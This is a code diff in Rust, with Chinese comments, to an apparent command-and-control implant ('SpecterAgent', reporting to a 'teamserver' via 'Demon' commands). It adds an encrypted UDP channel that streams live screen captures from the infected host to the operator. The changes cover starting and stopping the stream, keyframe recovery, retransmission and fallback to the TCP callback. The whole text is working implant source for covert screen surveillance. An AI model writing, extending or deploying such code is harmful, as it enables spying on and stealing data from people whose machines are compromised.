@@ -125,7 +125,7 @@ impl SpecterAgent {
             return false;
         }
         match parse_screen_action(payload) {
-            ScreenAction::Start => self.start_screen_stream(request_id),
+            ScreenAction::Start => self.start_screen_stream(request_id, payload),
             ScreenAction::Stop => self.stop_screen_stream(),
             ScreenAction::Ignore => warn!(
                 payload_len = payload.len(),
@@ -136,7 +136,7 @@ impl SpecterAgent {
     }
 
     /// 创建推流管道。重复启动只记一条日志，不重建编码器。
-    fn start_screen_stream(&mut self, request_id: u32) {
+    fn start_screen_stream(&mut self, request_id: u32, payload: &[u8]) {
         if self.screen_stream.is_some() {
             info!(request_id, "屏幕流已在运行，忽略重复启动");
             return;
@@ -157,11 +157,41 @@ impl SpecterAgent {
                 self.screen_error_streak = 0;
                 // 只在真正开始推流后提升定时器精度，空闲轮询保持系统默认。
                 enable_high_resolution_timer();
+                // UDP 只是加速通道：建链失败会退回 2590 回调，不影响推流可用性。
+                self.open_screen_udp(payload);
             }
             Err(error) => {
                 warn!(request_id, %error, "屏幕流启动失败（采集器/编码器不可用）");
             }
         }
+    }
+
+    /// 尝试为本次推流建立 UDP 加速通道。
+    ///
+    /// 只有 ECDH 会话能提供与 teamserver 一致的 32 字节会话密钥：屏幕密钥
+    /// 由它经 HKDF 派生，两端必须同源。Legacy 回调用的是 Demon AES key，
+    /// 派生结果与 teamserver 侧注册表对不上，因此直接跳过并继续走回调。
+    ///
+    /// 载荷格式见 `docs/SCREEN-STREAM-PROTOCOL.md` §10：动作字节之后是
+    /// 端口（大端 2 字节）与可选主机名。解析失败按「没给端点」处理，
+    /// 让配置值与回调 URL 主机名接管。
+    fn open_screen_udp(&mut self, payload: &[u8]) {
+        let session_key = match self.ecdh_session.as_ref() {
+            Some(session) => session.session_key,
+            None => {
+                info!("当前会话没有 ECDH 密钥，屏幕流继续走 TCP 回调");
+                return;
+            }
+        };
+
+        // 端点解析失败不是错误：主机名/端口都还有配置与回调 URL 两层兜底。
+        let endpoint = super::screen_udp::parse_screen_endpoint(payload).unwrap_or((None, 0));
+        self.screen_udp = super::screen_udp::ScreenUdpTransport::try_open(
+            self.agent_id,
+            &session_key,
+            &self.config,
+            endpoint,
+        );
     }
 
     /// 丢弃推流管道。DXGI/MF 对象随 `drop` 释放，不需要额外清理步骤。
@@ -171,6 +201,24 @@ impl SpecterAgent {
             disable_high_resolution_timer();
             info!(request_id = self.screen_request_id, "屏幕流已停止");
         }
+        // UDP 通道随之关闭；关闭前打一条汇总，便于区分「链路丢包」与
+        // 「采集/编码有问题」——前者看 NACK/重传/FEC，后者看失败计数。
+        if let Some(udp) = self.screen_udp.take() {
+            let stats = udp.stats();
+            info!(
+                datagrams_sent = stats.datagrams_sent,
+                datagrams_received = stats.datagrams_received,
+                datagrams_rejected = stats.datagrams_rejected,
+                frames_sent = stats.frames_sent,
+                frames_dropped = stats.frames_dropped,
+                fec_recoveries = stats.fec_recoveries,
+                nacks_sent = stats.nacks_sent,
+                retransmits_sent = stats.retransmits_sent,
+                idr_requests_received = stats.idr_requests_received,
+                send_failures = udp.send_failures(),
+                "屏幕 UDP 发端已关闭"
+            );
+        }
         self.screen_request_id = 0;
         self.screen_error_streak = 0;
     }
@@ -179,8 +227,27 @@ impl SpecterAgent {
     ///
     /// 没有新画面时 `pump()` 返回空列表，这是正常情况，不计失败。
     pub(super) async fn pump_and_send_screen(&mut self, transport: ScreenTransport) {
+        // UDP 通道必须每一拍无条件推进：即使这一拍采集失败，NACK、保活包与
+        // 对端的关键帧请求也要按时处理，否则对端会误判链路已断。
+        let keyframe_requested = match self.screen_udp.as_mut() {
+            Some(udp) => {
+                udp.pump();
+                udp.take_keyframe_request()
+            }
+            None => false,
+        };
+
         let pump_result = match self.screen_stream.as_mut() {
             Some(streamer) => {
+                if keyframe_requested {
+                    // 丢包后尽快恢复画面：立刻向编码器要一个 IDR，而不是等
+                    // 下一帧自然关键帧（默认 GOP 可能长达数秒）。
+                    if streamer.force_keyframe() {
+                        info!("收到对端关键帧请求，已通知编码器生成 IDR");
+                    } else {
+                        warn!("收到对端关键帧请求，但被编码器节流拦下，下一拍重试");
+                    }
+                }
                 // 统计整拍耗时：采集 + 转换 + 提交 + 取码流都算在内。
                 let pump_start = Instant::now();
                 let result = streamer.pump();
@@ -199,17 +266,39 @@ impl SpecterAgent {
         };
 
         for frame in frames {
-            let payload = match frame.encode() {
-                Ok(payload) => payload,
-                Err(error) => {
-                    // 编码失败只丢这一帧：帧序号继续走，接收端按序号差值补关键帧。
-                    warn!(frame_seq = frame.frame_seq, %error, "屏幕帧编码失败，丢弃该帧");
-                    continue;
-                }
-            };
+            let is_idr = frame.flags.is_keyframe();
             // 发送耗时单独统计：长连接失效、TLS 重建、网络抖动都会在这里体现。
             let send_start = Instant::now();
-            let sent = self.send_screen_payload(transport, &payload).await;
+            let sent = if self.screen_udp.is_some() {
+                // UDP 分支直接把裸载荷交给通道：分片、加密、FEC 与重传都在
+                // `ScreenChannel` 内部完成。这里若再套 `encode()` 的 26 字节
+                // 帧头，接收端会多解析一层直接判坏包。
+                let queued = self
+                    .screen_udp
+                    .as_mut()
+                    .is_some_and(|udp| udp.send_video_frame(&frame.payload, is_idr));
+                if !queued {
+                    // 单帧入队失败（内核发送队列满）只丢这一帧：接收端按序号
+                    // 缺口触发 NACK / 关键帧请求，下一帧 IDR 就能恢复画面。
+                    // 不能计入推流失败计数，否则队列抖动一次就会把整条 UDP
+                    // 通道关掉、退回高延迟的 TCP 回调。
+                    warn!(
+                        frame_seq = frame.frame_seq,
+                        bytes = frame.payload.len(),
+                        "屏幕 UDP 帧入队失败，丢弃该帧"
+                    );
+                }
+                true
+            } else {
+                match frame.encode() {
+                    Ok(payload) => self.send_screen_payload(transport, &payload).await,
+                    Err(error) => {
+                        // 编码失败只丢这一帧：帧序号继续走，接收端按序号差值补关键帧。
+                        warn!(frame_seq = frame.frame_seq, %error, "屏幕帧编码失败，丢弃该帧");
+                        continue;
+                    }
+                }
+            };
             if let Some(streamer) = self.screen_stream.as_mut() {
                 streamer.record_send_elapsed(send_start.elapsed());
             }
@@ -224,6 +313,9 @@ impl SpecterAgent {
     }
 
     /// 按会话类型发送一帧；返回是否成功。
+    ///
+    /// 只服务 TCP 回调通道：UDP 加速通道在 [`Self::pump_and_send_screen`]
+    /// 里直接把裸载荷交给 `screen_udp`，不会走到这里。
     async fn send_screen_payload(&mut self, transport: ScreenTransport, payload: &[u8]) -> bool {
         let command_id = u32::from(DemonCommand::CommandScreenStream);
         let request_id = self.screen_request_id;
@@ -300,8 +392,8 @@ impl SpecterAgent {
                 tokio::task::yield_now().await;
             } else {
                 // Tokio 定时器在 9 ms 级别会固定多睡 1.3~1.6 ms（本机实测）。
-                // 推流跑在多线程运行时上，
-                // 这里阻塞一个 worker 可以接受，换来更准的 33 ms 节拍。
+                // 本 agent 跑在 current_thread 运行时上，阻塞一个线程即阻塞全局；
+                // 但这段 sleep 本身就是主循环本体，占住线程换 33 ms 准节拍是划算的。
                 let sleep_start = Instant::now();
                 std::thread::sleep(sleep_for);
                 if let Some(streamer) = self.screen_stream.as_mut() {
